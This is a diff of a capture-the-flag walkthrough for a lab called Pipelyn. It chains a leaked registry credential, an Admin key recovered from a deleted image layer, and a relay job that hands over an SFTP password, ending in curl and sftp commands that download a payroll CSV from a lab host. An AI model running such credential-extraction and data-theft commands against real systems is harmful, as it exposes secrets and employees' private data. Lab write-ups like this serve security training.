@@ -2,19 +2,31 @@
 
 <!-- flag: FLAG_FINAL -->
 
+<dl class="finding">
+<dt>Findings</dt><dd>F11, then F2</dd>
+<dt>Severity</dt><dd><span class="sev sev-critical">Critical</span>A customer's install bundle leads to every employee's salary</dd>
+<dt>Challenge</dt><dd>Final, Chain, 500 points</dd>
+</dl>
+
 The final challenge chains the findings: from the credential in the agent bundle to the 2026
 payroll on HR's SFTP server.
 
-```text
-agent bundle ──F11──▶ cell/api:1.8 ──▶ Admin key ──F2──▶ own pool + agent + job ──▶ hr-sftp password ──▶ SFTP ──▶ salaries_2026.csv
-```
+<ol class="chain">
+<li>The agent bundle's pull credential also reads the old <code>cell/api:1.8</code> image (F11).</li>
+<li>A deleted layer of that image still holds the Admin key.</li>
+<li>The Admin key creates a pool, enrolls your agent and submits a job that names <code>hr-sftp</code> (F2).</li>
+<li>The relay hands your agent the SFTP password.</li>
+<li>The password reads all of <code>private/salaries_2026.csv</code> over SFTP.</li>
+</ol>
 
 Challenge 3 already showed the file, but a preview stops at 20 rows, and the sign-off is in the
 last row. With the connection's own password you read the whole file.
 
 ## Steps
 
-**1. The Admin key** (challenge 8, F11):
+### 1. The Admin key
+
+From challenge 8 (F11).
 
 Take the Admin key from the old `cell/api:1.8` image, as in [One Registry](08-one-registry.md):
 
@@ -28,7 +40,9 @@ ADMIN=$(curl -s -u "$AUTH" "$REGISTRY/v2/cell/api/blobs/$LAYER" | tar -xzOf - ap
   | sed -n 's/^ADMIN_API_KEY=//p')
 ```
 
-**2. The password of `hr-sftp`** (challenge 9, F2). Reuse the agent you enrolled in challenge 9 and
+### 2. The password of `hr-sftp`
+
+From challenge 9 (F2). Reuse the agent you enrolled in challenge 9 and
 its pool. If you have not enrolled one yet, do the enrollment steps of
 [Tailored Spec](09-tailored-spec.md) first.
 
@@ -48,7 +62,9 @@ HTTP 200 POST /relay/v1/jobs/job_10f52cc1f58f/lease
 HTTP 200 GET /relay/v1/jobs/job_10f52cc1f58f/secrets
 ```
 
-**3. The file.** HR's SFTP server is published on port 2222. The account is `hr`, as the connection
+### 3. The file
+
+HR's SFTP server is published on port 2222. The account is `hr`, as the connection
 says. `curl` speaks SFTP; `-k` skips the host key check, which is fine in the lab:
 
 ```bash
@@ -61,7 +77,7 @@ curl -s -k -u "hr:$SFTP_PASSWORD" sftp://pipelyn.localhost:2222/private/salaries
 2026-12,E000,Payroll sign-off 2026,HR,,Approved by J. Kuipers ref PIPE{payday_…}
 ```
 
-If your `curl` has no SFTP support, use the `sftp` client:
+If your `curl` has no SFTP support, use the `sftp` client instead:
 
 ```shell
 sftp -P 2222 hr@pipelyn.localhost
